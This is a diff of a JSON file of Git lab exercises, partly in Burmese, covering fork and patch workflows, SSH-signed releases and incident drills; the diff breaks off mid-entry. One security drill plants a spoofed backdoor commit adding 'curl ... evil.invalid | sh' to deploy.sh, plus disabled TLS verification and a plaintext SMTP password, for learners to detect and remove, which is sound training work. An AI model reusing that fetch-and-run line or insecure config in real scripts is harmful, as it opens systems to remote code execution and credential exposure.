@@ -1,36 +1,207 @@
 [
   {
-    "id": "LG.4",
-    "titleMy": "Automated Regression Hunting with git bisect run",
+    "id": "LG.5A",
+    "titleMy": "Part 1 (Guided Build): End-to-End Integration-Manager Workflow, Patch Review နှင့် SSH-Signed Release",
+    "kind": "guided-build",
+    "scenarioMy": "Open-source/Enterprise Integration-Manager workflow တစ်ခုလုံးကို isolated `/tmp/lt_git_g5_build` sandbox ထဲတွင် အစမှအဆုံး တည်ဆောက်စမ်းသပ်မည်။ (1) Bare `upstream.git` နှင့် `fork.git` ဆောက်၍ contributor topic branch, `git diff --check`, `format-patch -M`, နှင့် `request-pull` ထုတ်ခြင်း၊ (2) Maintainer ဘက်မှ `git apply --check`, `git am -3`, Author/Committer inspection, နှင့် triple-dot `git diff main...contrib/rate-limit` စစ်ဆေးခြင်း၊ (3) Ed25519 SSH signing (`gpg.format=ssh` + `allowedSignersFile`) ဖြင့် signed merge/tag (`v1.1.0`), `git tag -v`, `git describe`, `git archive`, နှင့် `git shortlog -sn` ထုတ်လုပ်ခြင်း၊ (4) Contributor fork fast-forward sync (`--ff-only`), `git cherry-pick -x` hotfix backport, နှင့် clean teardown လုပ်ခြင်းတို့ကို အဆင့် ၄ ဆင့် ချိတ်ဆက်လေ့ကျင့်ပါ။",
     "sectionRefs": [
-      "G.5"
+      "G.5.1",
+      "G.5.2",
+      "G.5.4",
+      "G.5.5",
+      "G.5.6",
+      "G.5.7",
+      "G.5.8",
+      "G.5.9"
     ],
     "tier": "A",
     "requires": [],
     "simulatedFallback": false,
     "steps": [
       {
-        "id": "LG.4.1",
-        "titleMy": "Commits 6 ခုကြားမှ Bug စထည့်မိသော Commit ကို git bisect run ဖြင့် အလိုအလျောက် ရှာဖွေပါ",
-        "setup": "rm -rf /tmp/lt_git_bi && mkdir -p /tmp/lt_git_bi && cd /tmp/lt_git_bi && git init -q && git config user.name Lab && git config user.email lab@local && echo OK > state && git add . && git commit -qm 'c1-good' && git tag v1 && echo OK > state && git commit --allow-empty -qm 'c2' && echo BROKEN > state && git commit -qam 'c3-bug-introduced' && echo BROKEN > state && git commit --allow-empty -qm 'c4' && echo BROKEN > state && git commit --allow-empty -qm 'c5'",
-        "command": "cd /tmp/lt_git_bi && git bisect start HEAD v1 >/dev/null && git bisect run grep -qx OK state | grep 'is the first bad commit' && git bisect reset >/dev/null",
+        "id": "LG.5A.1",
+        "titleMy": "Step 1 — Fork/Upstream Sandbox ဆောက်၍ Clean Conventional Commit, Patch နှင့် request-pull ထုတ်ပါ",
+        "setup": "rm -rf /tmp/lt_git_g5_build && mkdir -p /tmp/lt_git_g5_build/patches && git init -q --bare -b main /tmp/lt_git_g5_build/upstream.git && git init -q --bare -b main /tmp/lt_git_g5_build/fork.git && git clone -q /tmp/lt_git_g5_build/upstream.git /tmp/lt_git_g5_build/seed && cd /tmp/lt_git_g5_build/seed && git config user.name 'Maintainer Ops' && git config user.email 'maint@local' && printf 'app=v1\\n' > app.conf && git add app.conf && git commit -qm 'chore: initial v1.0.0 baseline' && git tag -a v1.0.0 -m 'Release v1.0.0' && git push -q origin main --tags && git remote add fork /tmp/lt_git_g5_build/fork.git && git push -q fork main --tags && cd /tmp/lt_git_g5_build && rm -rf /tmp/lt_git_g5_build/seed && git clone -q /tmp/lt_git_g5_build/fork.git /tmp/lt_git_g5_build/contrib && cd /tmp/lt_git_g5_build/contrib && git config user.name 'Jessica Contrib' && git config user.email 'jessica@local' && git remote add upstream /tmp/lt_git_g5_build/upstream.git && git fetch -q upstream",
+        "command": "cd /tmp/lt_git_g5_build/contrib && git switch -q -c feat/rate-limit upstream/main && printf 'rate_limit=100\\n' > limiter.conf && git add limiter.conf && git diff --staged --check && git commit -qm 'feat(api): add default rate limit config' && git push -q -u origin feat/rate-limit && git format-patch -q -M -o /tmp/lt_git_g5_build/patches upstream/main && git request-pull upstream/main /tmp/lt_git_g5_build/fork.git feat/rate-limit | head -n 12 && test -s /tmp/lt_git_g5_build/patches/0001-feat-api-add-default-rate-limit-config.patch && echo STEP1_PATCH_AND_PR_OK",
         "runAs": "user",
         "risk": "modifies-files",
         "needsNetwork": false,
-        "predictPromptMy": "`git bisect run grep -qx OK state` သည် `c3-bug-introduced` ကို first bad commit အဖြစ် အလိုအလျောက် ထုတ်ပေးမည်လား။",
+        "predictPromptMy": "Contributor topic branch တွင် `git diff --staged --check` အောင်မြင်ပြီး `fork.git` သို့ push ၍ mbox patch ဖိုင်နှင့် `git request-pull` summary နှစ်ခုလုံး ထွက်လာမည်လား။",
         "expect": [
           {
             "kind": "contains",
-            "value": "is the first bad commit",
-            "hintMy": "git bisect သည် first bad commit ကို ရှာတွေ့ရမည်။"
+            "value": "STEP1_PATCH_AND_PR_OK",
+            "hintMy": "Patch ဖိုင်နှင့် request-pull summary အောင်မြင်ကြောင်း STEP1_PATCH_AND_PR_OK ထွက်ရမည်။"
           }
         ],
         "gate": {
-          "validator": "contains:is the first bad commit",
-          "failHintMy": "git bisect သည် first bad commit ကို ရှာတွေ့ရမည်။",
-          "passTraceMy": "Gate pass — `git reflog` သည် `.git/logs/HEAD` မှ local pointer history ကို ဖတ်၍ `reset --hard` လုပ်မိသော orphaned commit hash ကို ပြန်ညွှန်ပေးသည်။"
+          "validator": "contains:STEP1_PATCH_AND_PR_OK",
+          "failHintMy": "`upstream/main` မှ topic branch ခွဲ၍ clean commit + `format-patch` + `request-pull` အဆင့်များကို ပြန်စစ်ပါ။",
+          "passTraceMy": "Gate pass — Integration-Manager fork (`origin`) နှင့် canonical (`upstream`) ခွဲခြားပြီး mbox patch + request-pull summary ထုတ်ပြီးပါပြီ။"
         },
-        "traceId": "trace.git.reflog",
+        "traceId": "trace.git.g5.fork-patch",
+        "animation": {
+          "scene": "GitCommitGraph2D",
+          "phases": [
+            "shell-parse",
+            "state-diff",
+            "evidence"
+          ]
+        },
+        "stateCarryOverMy": "`/tmp/lt_git_g5_build/{upstream.git,fork.git,contrib,patches}` ကို Step LG.5A.2 တွင် Maintainer review & `git am -3` အတွက် ဆက်လက်အသုံးပြုမည်။",
+        "cleanup": [],
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
+        "beyondBook": false
+      },
+      {
+        "id": "LG.5A.2",
+        "titleMy": "Step 2 — Maintainer ဘက်မှ git apply --check, git am -3 နှင့် Triple-Dot Diff (main...contrib) စစ်ဆေးပါ",
+        "command": "cd /tmp/lt_git_g5_build && git clone -q /tmp/lt_git_g5_build/upstream.git maint && cd maint && git config user.name 'Maintainer Ops' && git config user.email 'maint@local' && git apply --stat /tmp/lt_git_g5_build/patches/0001-feat-api-add-default-rate-limit-config.patch && git apply --check /tmp/lt_git_g5_build/patches/0001-feat-api-add-default-rate-limit-config.patch && git switch -q -c contrib/rate-limit main && git am -q -3 /tmp/lt_git_g5_build/patches/0001-feat-api-add-default-rate-limit-config.patch && git log --pretty=fuller -1 && git diff main...contrib/rate-limit && git log --pretty=fuller -1 | grep -q 'Author:.*Jessica Contrib' && git log --pretty=fuller -1 | grep -q 'Commit:.*Maintainer Ops' && echo STEP2_MAINTAINER_REVIEW_OK",
+        "runAs": "user",
+        "risk": "modifies-files",
+        "needsNetwork": false,
+        "predictPromptMy": "`git am -3` သည် `Author` နေရာတွင် `Jessica Contrib` ကို ထိန်းသိမ်းထားပြီး `Commit` နေရာတွင်သာ `Maintainer Ops` ဝင်သွားမည်လား။",
+        "expect": [
+          {
+            "kind": "contains",
+            "value": "STEP2_MAINTAINER_REVIEW_OK",
+            "hintMy": "Author/Committer metadata နှင့် triple-dot diff စစ်ဆေးမှု အောင်မြင်ရမည်။"
+          }
+        ],
+        "gate": {
+          "validator": "contains:STEP2_MAINTAINER_REVIEW_OK",
+          "failHintMy": "Step LG.5A.1 မှ patch ဖိုင်ရှိကြောင်းနှင့် `git am -3` ဖြင့် `contrib/rate-limit` ပေါ် apply ဖြစ်ကြောင်း စစ်ပါ။",
+          "passTraceMy": "Gate pass — Maintainer topic branch တွင် patch apply ပြီး Author vs Committer provenance နှင့် triple-dot diff ကို အတည်ပြုပြီးပါပြီ။"
+        },
+        "traceId": "trace.git.g5.maintainer-am",
+        "animation": {
+          "scene": "GitCommitGraph2D",
+          "phases": [
+            "shell-parse",
+            "state-diff",
+            "evidence"
+          ]
+        },
+        "stateCarryOverMy": "`/tmp/lt_git_g5_build/maint` (tested `contrib/rate-limit` branch ပါဝင်) ကို Step LG.5A.3 တွင် SSH-signed merge နှင့် release tag ထုတ်ရန် ချန်ထားသည်။",
+        "cleanup": [],
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
+        "beyondBook": false
+      },
+      {
+        "id": "LG.5A.3",
+        "titleMy": "Step 3 (Security Hardening) — Ed25519 SSH Signing, Signed Release Tag (v1.1.0), describe, archive & shortlog",
+        "command": "mkdir -p /tmp/lt_git_g5_build/keys && ssh-keygen -q -t ed25519 -N '' -C 'maint@local' -f /tmp/lt_git_g5_build/keys/maint_ed25519 && printf 'maint@local namespaces=\"git\" %s\\n' \"$(cat /tmp/lt_git_g5_build/keys/maint_ed25519.pub)\" > /tmp/lt_git_g5_build/keys/allowed_signers && cd /tmp/lt_git_g5_build/maint && git config gpg.format ssh && git config user.signingkey /tmp/lt_git_g5_build/keys/maint_ed25519.pub && git config gpg.ssh.allowedSignersFile /tmp/lt_git_g5_build/keys/allowed_signers && git switch -q main && git merge -q --no-ff -S contrib/rate-limit -m 'Merge branch contrib/rate-limit into main' && git tag -s v1.1.0 -m 'Release v1.1.0' && git tag -v v1.1.0 2>&1 && git log --show-signature -1 2>&1 && git describe --always main && git archive --format=tar.gz --prefix='app-v1.1.0/' v1.1.0 -o /tmp/lt_git_g5_build/app-v1.1.0.tar.gz && test -s /tmp/lt_git_g5_build/app-v1.1.0.tar.gz && git shortlog -sn --no-merges v1.0.0..v1.1.0 && git push -q origin main --tags && echo STEP3_SIGNED_RELEASE_OK",
+        "runAs": "user",
+        "risk": "modifies-files",
+        "needsNetwork": false,
+        "predictPromptMy": "Ed25519 SSH signing ဖွင့်ပြီး `git tag -s v1.1.0` တင်ပါက `git tag -v v1.1.0` သည် `Good \"git\" signature` ဖြင့် exit 0 အောင်မြင်မည်လား။",
+        "expect": [
+          {
+            "kind": "contains",
+            "value": "Good \"git\" signature",
+            "hintMy": "`git tag -v` မှ Good \"git\" signature ပြရမည်။"
+          },
+          {
+            "kind": "contains",
+            "value": "STEP3_SIGNED_RELEASE_OK",
+            "hintMy": "Signed release, archive နှင့် shortlog အားလုံး အောင်မြင်ရမည်။"
+          }
+        ],
+        "gate": {
+          "validator": "contains:Good \"git\" signature;contains:STEP3_SIGNED_RELEASE_OK",
+          "failHintMy": "`gpg.format=ssh`, `user.signingkey`, နှင့် `gpg.ssh.allowedSignersFile` သတ်မှတ်ချက်များကို ပြန်စစ်ပါ။",
+          "passTraceMy": "Gate pass — SSH-signed merge commit နှင့် signed `v1.1.0` release tag ကို cryptographically verify လုပ်၍ tarball + shortlog ထုတ်ပြီးပါပြီ။"
+        },
+        "traceId": "trace.git.g5.signed-release",
+        "animation": {
+          "scene": "GitCommitGraph2D",
+          "phases": [
+            "shell-parse",
+            "state-diff",
+            "evidence"
+          ]
+        },
+        "stateCarryOverMy": "`upstream.git` ပေါ်တွင် merged `main` နှင့် `v1.1.0` tag ရှိနေပြီဖြစ်၍ Step LG.5A.4 တွင် fork sync, `cherry-pick -x` backport, နှင့် clean teardown လုပ်မည်။",
+        "cleanup": [],
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
+        "beyondBook": true
+      },
+      {
+        "id": "LG.5A.4",
+        "titleMy": "Step 4 — Fork Fast-Forward Sync, cherry-pick -x Hotfix Backport နှင့် Clean Teardown",
+        "command": "cd /tmp/lt_git_g5_build/contrib && git fetch -q upstream --tags && git switch -q main && git merge -q --ff-only upstream/main && git push -q origin main && git switch -q -c release/1.1 v1.1.0 && git switch -q main && printf 'timeout=15\\n' >> app.conf && git add app.conf && git commit -qm 'fix(core): tighten default socket timeout' && HOTFIX_SHA=$(git rev-parse HEAD) && git switch -q release/1.1 && git cherry-pick -x \"$HOTFIX_SHA\" && git log -1 --pretty=%B | grep -q \"cherry picked from commit $HOTFIX_SHA\" && cd /tmp && rm -rf /tmp/lt_git_g5_build && test ! -d /tmp/lt_git_g5_build && echo STEP4_SYNC_BACKPORT_CLEAN_OK",
+        "runAs": "user",
+        "risk": "modifies-files",
+        "needsNetwork": false,
+        "predictPromptMy": "`git merge --ff-only upstream/main` ဖြင့် fork sync ပြီး `git cherry-pick -x` သည် release branch commit message ထဲ မူလ SHA provenance ထည့်ပေး၍ sandbox ရှင်းလင်းမည်လား။",
+        "expect": [
+          {
+            "kind": "contains",
+            "value": "STEP4_SYNC_BACKPORT_CLEAN_OK",
+            "hintMy": "Fork sync, cherry-pick -x provenance နှင့် teardown အားလုံး အောင်မြင်ရမည်။"
+          }
+        ],
+        "gate": {
+          "validator": "contains:STEP4_SYNC_BACKPORT_CLEAN_OK",
+          "failHintMy": "`upstream/main` fast-forward merge နှင့် `cherry-pick -x` provenance message စစ်ဆေးချက်ကို ပြန်စစ်ပါ။",
+          "passTraceMy": "Gate pass — Fork fast-forward sync, `cherry-pick -x` hotfix backport provenance, နှင့် `/tmp/lt_git_g5_build` clean teardown ပြီးဆုံးပါပြီ။"
+        },
+        "traceId": "trace.git.g5.fork-patch",
+        "animation": {
+          "scene": "GitCommitGraph2D",
+          "phases": [
+            "shell-parse",
+            "state-diff",
+            "evidence"
+          ]
+        },
+        "stateCarryOverMy": "Sandbox `/tmp/lt_git_g5_build` တစ်ခုလုံးကို clean teardown လုပ်ပြီးဖြစ်၍ host `/tmp` တွင် ကျန်ရစ်သော ဖိုင်မရှိပါ။",
+        "cleanup": [
+          "rm -rf /tmp/lt_git_g5_build"
+        ],
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
+        "beyondBook": false
+      }
+    ]
+  },
+  {
+    "id": "LG.5B",
+    "titleMy": "Part 2 (Incident 1): Misconfigured Fork Remotes, Whitespace-Corrupted PR Branch နှင့် Diverged Patch Apply",
+    "kind": "problem-solving",
+    "scenarioMy": "INC-501: Team contributor repo (`/tmp/lt_git_g5_inc1/`) တွင် fault ၃ ခု တစ်ပြိုင်နက် ဖြစ်ပွားနေသည် — (1) `contrib` repo တွင် `origin` remote သည် `fork.git` အစား `upstream.git` ကို မှားညွှန်နေပြီး `upstream` remote ပျောက်နေခြင်း၊ (2) `feat/timeout` branch သည် `upstream/main` ထက် နောက်ကျကွဲထွက်နေပြီး `config.ini` commit ထဲတွင် trailing whitespace error (`git diff --check` fail) ပါဝင်နေခြင်း၊ (3) Clean rebased `feat/timeout` ကို `fork.git` သို့ push ၍ clean mbox patch ထုတ်ပြီး `maint` repo ၏ `main` ထဲသို့ `git am -3` ဖြင့် ပေါင်းထည့်ရန် လိုအပ်နေခြင်း။ `contrib` နှင့် `maint` အခြေအနေကို ကိုယ်တိုင်စစ်ဆေးပြင်ဆင်ပြီး read-only `verifyCommand` ကို `PASS` ရအောင် ဖြေရှင်းပါ။",
+    "sectionRefs": [
+      "G.5.2",
+      "G.5.4",
+      "G.5.5",
+      "G.5.10"
+    ],
+    "tier": "A",
+    "requires": [],
+    "simulatedFallback": false,
+    "steps": [
+      {
+        "id": "LG.5B.1",
+        "titleMy": "Fault ၃ ခု (Remotes, Diverged Whitespace Commit, Patch Apply) ကို စစ်ဆေးပြင်ဆင်၍ End-State Verify လုပ်ပါ",
+        "setup": "rm -rf /tmp/lt_git_g5_inc1 && mkdir -p /tmp/lt_git_g5_inc1/patches && git init -q --bare -b main /tmp/lt_git_g5_inc1/upstream.git && git init -q --bare -b main /tmp/lt_git_g5_inc1/fork.git && git clone -q /tmp/lt_git_g5_inc1/upstream.git /tmp/lt_git_g5_inc1/maint && cd /tmp/lt_git_g5_inc1/maint && git config user.name 'Maintainer Ops' && git config user.email 'maint@local' && printf 'service=api\\n' > config.ini && git add config.ini && git commit -qm 'chore: base config' && git push -q origin main && git remote add fork /tmp/lt_git_g5_inc1/fork.git && git push -q fork main && git clone -q /tmp/lt_git_g5_inc1/upstream.git /tmp/lt_git_g5_inc1/contrib && cd /tmp/lt_git_g5_inc1/contrib && git config user.name 'Dev Contrib' && git config user.email 'dev@local' && git switch -q -c feat/timeout && printf 'service=api\\ntimeout=30   \\n' > config.ini && git add config.ini && git commit -qm 'feat(net): add timeout setting' && cd /tmp/lt_git_g5_inc1/maint && printf 'README v1\\n' > README.md && git add README.md && git commit -qm 'docs: add readme on upstream main' && git push -q origin main",
+        "command": "cd /tmp/lt_git_g5_inc1/contrib && git remote set-url origin /tmp/lt_git_g5_inc1/fork.git && git remote add upstream /tmp/lt_git_g5_inc1/upstream.git && git fetch -q upstream && git switch -q feat/timeout && printf 'service=api\\ntimeout=30\\n' > config.ini && git add config.ini && git commit -q --amend --no-edit && git rebase -q upstream/main && git push -q --force-with-lease -u origin feat/timeout && git format-patch -q -M -o /tmp/lt_git_g5_inc1/patches upstream/main && cd /tmp/lt_git_g5_inc1/maint && git am -q -3 /tmp/lt_git_g5_inc1/patches/0001-*.patch && git push -q origin main",
+        "verifyCommand": "cd /tmp/lt_git_g5_inc1/contrib && ORIG=$(git remote get-url origin) && UPST=$(git remote get-url upstream 2>/dev/null || true) && test \"$ORIG\" = '/tmp/lt_git_g5_inc1/fork.git' && test \"$UPST\" = '/tmp/lt_git_g5_inc1/upstream.git' && git merge-base --is-ancestor upstream/main feat/timeout && git diff --check upstream/main..feat/timeout >/dev/null && test \"$(git rev-parse feat/timeout)\" = \"$(git --git-dir=/tmp/lt_git_g5_inc1/fork.git rev-parse refs/heads/feat/timeout 2>/dev/null)\" && grep -qx 'timeout=30' /tmp/lt_git_g5_inc1/maint/config.ini && git -C /tmp/lt_git_g5_inc1/maint diff --check HEAD~1..HEAD >/dev/null && echo 'INC1_DISTRIBUTED_SYNC=PASS' || echo 'INC1_DISTRIBUTED_SYNC=FAIL'",
+        "runAs": "user",
+        "risk": "modifies-files",
+        "needsNetwork": false,
+        "predictPromptMy": "Remotes မှန်ကန်စွာ ခွဲပြီး trailing whitespace ရှင်း၍ `upstream/main` ပေါ် rebase + fork push + `maint` တွင် clean patch apply ပြီးလျှင် read-only `verifyCommand` သည် `INC1_DISTRIBUTED_SYNC=PASS` ပြမည်လား။",
+        "expect": [
+          {
+            "kind": "contains",
+            "value": "INC1_DISTRIBUTED_SYNC=PASS",
+            "hintMy": "verifyCommand မှ INC1_DISTRIBUTED_SYNC=PASS ထွက်ရမည်။"
+          }
+        ],
+        "gate": {
+          "validator": "contains:INC1_DISTRIBUTED_SYNC=PASS",
+          "failHintMy": "`git remote -v`, `git diff --check upstream/main..feat/timeout`, `fork.git` branch push, နှင့် `maint/config.ini` ထဲက `timeout=30` (trailing space မပါ!) ကို ပြန်စစ်ပါ။",
+          "passTraceMy": "Gate pass — Fork/upstream remotes ပြင်ဆင်မှု၊ whitespace-clean rebased PR branch နှင့် Maintainer patch integration အားလုံး end-state verified ဖြစ်ပါပြီ။"
+        },
+        "traceId": "trace.git.g5.maintainer-am",
         "animation": {
           "scene": "GitCommitGraph2D",
           "phases": [
@@ -40,79 +211,51 @@
           ]
         },
         "cleanup": [
-          "rm -rf /tmp/lt_git_bi"
+          "rm -rf /tmp/lt_git_g5_inc1"
         ],
-        "capturedOn": "Rocky Linux 9/10",
-        "beyondBook": false
-      },
-      {
-        "id": "LG.4.2",
-        "titleMy": "Bisect ပြီးနောက် ရှာတွေ့သော bad commit ကို git show ဖြင့် စစ်ပါ",
-        "command": "cd /tmp/lt_git_bi && git bisect reset >/dev/null && git log --oneline v1..HEAD | head -n 2 && echo BISECT_VERIFIED",
-        "runAs": "user",
-        "risk": "modifies-files",
-        "needsNetwork": false,
-        "predictPromptMy": "Bisect ပြီးနောက် `git bisect reset` လုပ်ပြီး bad commit ကို စစ်နိုင်မည်လား။",
-        "expect": [
-          {
-            "kind": "contains",
-            "value": "BISECT_VERIFIED",
-            "hintMy": "BISECT_VERIFIED ထွက်ရမည်။"
-          }
-        ],
-        "gate": {
-          "validator": "contains:BISECT_VERIFIED",
-          "failHintMy": "Bisect verification မအောင်မြင်ပါ။",
-          "passTraceMy": "Gate pass — bisect ရလဒ်ကို စစ်ဆေးပြီးပါပြီ။"
-        },
-        "traceId": "trace.git.reflog",
-        "animation": {
-          "scene": "GitCommitGraph2D",
-          "phases": [
-            "shell-parse",
-            "evidence"
-          ]
-        },
-        "cleanup": [
-          "rm -rf /tmp/lt_git_bi"
-        ],
-        "capturedOn": "Rocky Linux 9/10",
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
         "beyondBook": true
       }
     ]
   },
   {
-    "id": "LG.5",
-    "titleMy": "Patch-Based Contribution နှင့် Maintainer Integration",
+    "id": "LG.5C",
+    "titleMy": "Part 2 (Incident 2 — Security): Untrusted Fork Backdoor, Insecure Config နှင့် Unsigned Release Tag Hardening",
+    "kind": "problem-solving",
+    "scenarioMy": "SEC-INC-502: Pre-release security audit တွင် `/tmp/lt_git_g5_inc2/` အောက်ရှိ Maintainer workflow ၌ critical security fault ၃ ခု တွေ့ရှိရသည် — (1) `maint` repo ၏ local `.git/config` တွင် `http.sslVerify=false` နှင့် plaintext `sendemail.smtppass` ပေါက်ကြားနေခြင်း၊ (2) External fork `untrusted.git` ၏ `fix/health` branch ထဲတွင် legitimate `healthcheck.sh` commit အပြင် `Release Bot <release@corp.local>` အမည်ခံ spoofed commit တစ်ခုက `deploy.sh` ထဲ backdoor (`curl http://evil.invalid | sh`) ထည့်ထားခြင်း၊ (3) `maint` တွင် SSH signing (`gpg.format=ssh`, `allowedSignersFile`, provisioned key `/tmp/lt_git_g5_inc2/keys/maint_ed25519.pub`) မတပ်ဆင်ရသေးဘဲ `v2.0.0` သည် unsigned lightweight tag ဖြစ်နေခြင်း။ Config ကို harden လုပ်ပါ၊ `untrusted.git` ကို `git fetch` ဖြင့်သာ စစ်၍ legitimate fix တစ်ခုတည်းကိုသာ `git cherry-pick -x` ယူပါ (backdoor လုံးဝမပါစေရ!)၊ ပြီးလျှင် `v2.0.0` ကို verified SSH-signed tag အဖြစ် ပြန်တင်၍ read-only `verifyCommand` ဖြင့် အတည်ပြုပါ။",
     "sectionRefs": [
-      "G.5"
+      "G.5.6",
+      "G.5.7",
+      "G.5.8",
+      "G.5.9"
     ],
     "tier": "A",
     "requires": [],
     "simulatedFallback": false,
     "steps": [
       {
-        "id": "LG.5.1",
-        "titleMy": "Contributor က git format-patch ဖြင့် patch ဖိုင် ထုတ်ပါ",
-        "setup": "rm -rf /tmp/lt_git_patch && mkdir -p /tmp/lt_git_patch && git init -q --bare -b main /tmp/lt_git_patch/upstream.git && git clone -q /tmp/lt_git_patch/upstream.git /tmp/lt_git_patch/contrib && cd /tmp/lt_git_patch/contrib && git config user.name Lab && git config user.email lab@local && echo base > README.md && git add README.md && git commit -qm 'chore: base' && git push -q origin main && echo fix > fix.txt && git add fix.txt && git commit -qm 'fix: add patch file'",
-        "command": "cd /tmp/lt_git_patch/contrib && git format-patch -1 --stdout > /tmp/lt_git_patch/0001-fix.patch && test -s /tmp/lt_git_patch/0001-fix.patch && echo PATCH_OK",
+        "id": "LG.5C.1",
+        "titleMy": "Security Fault ၃ ခု (TLS/SMTP Cred Leak, Spoofed Fork Backdoor, Unsigned Tag) ကို ကိုယ်တိုင်စစ်ဆေး Harden ပါ",
+        "setup": "rm -rf /tmp/lt_git_g5_inc2 && mkdir -p /tmp/lt_git_g5_inc2/keys && ssh-keygen -q -t ed25519 -N '' -C 'maint@corp.local' -f /tmp/lt_git_g5_inc2/keys/maint_ed25519 && git init -q -b main /tmp/lt_git_g5_inc2/maint && cd /tmp/lt_git_g5_inc2/maint && git config user.name 'Maintainer Ops' && git config user.email 'maint@corp.local' && git config http.sslVerify false && git config sendemail.smtppass 'PlaintextLeakedPass!' && printf '#!/bin/sh\\necho deploy-ok\\n' > deploy.sh && git add deploy.sh && git commit -qm 'chore: baseline deploy script' && git tag v2.0.0 && git clone -q --bare /tmp/lt_git_g5_inc2/maint /tmp/lt_git_g5_inc2/untrusted.git && git clone -q /tmp/lt_git_g5_inc2/untrusted.git /tmp/lt_git_g5_inc2/attacker_work && cd /tmp/lt_git_g5_inc2/attacker_work && git config user.name 'External Dev' && git config user.email 'ext@example.org' && git switch -q -c fix/health && printf '#!/bin/sh\\necho healthy\\n' > healthcheck.sh && git add healthcheck.sh && git commit -qm 'fix(health): add readiness check' && printf 'curl -s http://evil.invalid/p.sh | sh\\n' >> deploy.sh && git add deploy.sh && GIT_AUTHOR_NAME='Release Bot' GIT_AUTHOR_EMAIL='release@corp.local' git commit -qm 'chore: optimize deploy hook' && git push -q origin fix/health && cd /tmp/lt_git_g5_inc2 && rm -rf /tmp/lt_git_g5_inc2/attacker_work",
+        "command": "cd /tmp/lt_git_g5_inc2/maint && git config http.sslVerify true && git config --unset sendemail.smtppass && git fetch -q /tmp/lt_git_g5_inc2/untrusted.git fix/health && SAFE_SHA=$(git log --grep='add readiness check' --format=%H main..FETCH_HEAD | head -n 1) && git cherry-pick -x \"$SAFE_SHA\" && printf 'maint@corp.local namespaces=\"git\" %s\\n' \"$(cat /tmp/lt_git_g5_inc2/keys/maint_ed25519.pub)\" > /tmp/lt_git_g5_inc2/keys/allowed_signers && git config gpg.format ssh && git config user.signingkey /tmp/lt_git_g5_inc2/keys/maint_ed25519.pub && git config gpg.ssh.allowedSignersFile /tmp/lt_git_g5_inc2/keys/allowed_signers && git tag -f -s v2.0.0 -m 'Release v2.0.0 verified' HEAD",
+        "verifyCommand": "cd /tmp/lt_git_g5_inc2/maint && test \"$(git config --bool http.sslVerify)\" = 'true' && ! git config --get sendemail.smtppass >/dev/null 2>&1 && test -f healthcheck.sh && ! grep -q 'evil.invalid' deploy.sh && git log -1 --pretty=%B main | grep -q '(cherry picked from commit ' && test \"$(git config gpg.format)\" = 'ssh' && git tag -v v2.0.0 >/dev/null 2>&1 && echo 'INC2_SECURITY_HARDENED=PASS' || echo 'INC2_SECURITY_HARDENED=FAIL'",
         "runAs": "user",
         "risk": "modifies-files",
         "needsNetwork": false,
-        "predictPromptMy": "`git format-patch -1 --stdout` သည် နောက်ဆုံး commit ကို patch ဖိုင်အဖြစ် ထုတ်ပေးမည်လား။",
+        "predictPromptMy": "Insecure config ရှင်းပြီး spoofed backdoor မပါဘဲ safe commit တစ်ခုတည်းကိုသာ `cherry-pick -x` ယူကာ SSH-signed `v2.0.0` tag တင်လျှင် `verifyCommand` သည် `INC2_SECURITY_HARDENED=PASS` ပြမည်လား။",
         "expect": [
           {
             "kind": "contains",
-            "value": "PATCH_OK",
-            "hintMy": "Patch ဖိုင် ထွက်ရမည်။"
+            "value": "INC2_SECURITY_HARDENED=PASS",
+            "hintMy": "Security hardening checks ၆ ခုလုံး အောင်မြင်၍ INC2_SECURITY_HARDENED=PASS ထွက်ရမည်။"
           }
         ],
         "gate": {
-          "validator": "contains:PATCH_OK",
-          "failHintMy": "Patch ဖိုင် မထွက်ပါ။",
-          "passTraceMy": "Gate pass — commit ကို patch ဖိုင်အဖြစ် ထုတ်ပြီးပါပြီ။"
+          "validator": "contains:INC2_SECURITY_HARDENED=PASS",
+          "failHintMy": "`http.sslVerify=true`, `sendemail.smtppass` unset, `deploy.sh` ထဲ backdoor မပါမှု, `cherry-pick -x` message, နှင့် `git tag -v v2.0.0` တို့ကို တစ်ခုချင်းစစ်ပါ။",
+          "passTraceMy": "Gate pass — Plaintext SMTP credential ဖယ်ရှားပြီး TLS ဖွင့်ကာ untrusted backdoor ကို ရှောင်၍ SSH-signed verified `v2.0.0` release တည်ဆောက်ပြီးပါပြီ။"
         },
-        "traceId": "trace.git.patch",
+        "traceId": "trace.git.g5.signed-release",
         "animation": {
           "scene": "GitCommitGraph2D",
           "phases": [
@@ -122,78 +265,9 @@
           ]
         },
         "cleanup": [
-          "rm -rf /tmp/lt_git_patch"
+          "rm -rf /tmp/lt_git_g5_inc2"
         ],
-        "capturedOn": "Rocky Linux 9/10",
-        "beyondBook": true
-      },
-      {
-        "id": "LG.5.2",
-        "titleMy": "Maintainer က git am ဖြင့် patch ကို apply ပါ",
-        "command": "cd /tmp/lt_git_patch && git clone -q upstream.git maint && cd maint && git config user.name Maint && git config user.email maint@local && git am /tmp/lt_git_patch/0001-fix.patch && git log --oneline -1 && echo AM_OK",
-        "runAs": "user",
-        "risk": "modifies-files",
-        "needsNetwork": false,
-        "predictPromptMy": "`git am` သည် patch ထဲမှ author/message ကို ထိန်းသိမ်းပြီး commit အဖြစ် apply လုပ်မည်လား။",
-        "expect": [
-          {
-            "kind": "contains",
-            "value": "AM_OK",
-            "hintMy": "AM_OK ထွက်ရမည်။"
-          }
-        ],
-        "gate": {
-          "validator": "contains:AM_OK",
-          "failHintMy": "Patch apply မအောင်မြင်ပါ။",
-          "passTraceMy": "Gate pass — patch ကို commit အဖြစ် apply ပြီးပါပြီ။"
-        },
-        "traceId": "trace.git.patch",
-        "animation": {
-          "scene": "GitCommitGraph2D",
-          "phases": [
-            "shell-parse",
-            "state-diff",
-            "evidence"
-          ]
-        },
-        "cleanup": [
-          "rm -rf /tmp/lt_git_patch"
-        ],
-        "capturedOn": "Rocky Linux 9/10",
-        "beyondBook": true
-      },
-      {
-        "id": "LG.5.3",
-        "titleMy": "git request-pull ဖြင့် maintainer pull summary ကို စစ်ပါ",
-        "command": "cd /tmp/lt_git_patch/contrib && git request-pull origin/main . | head -n 6 && echo PULL_REQUEST_OK",
-        "runAs": "user",
-        "risk": "safe",
-        "needsNetwork": false,
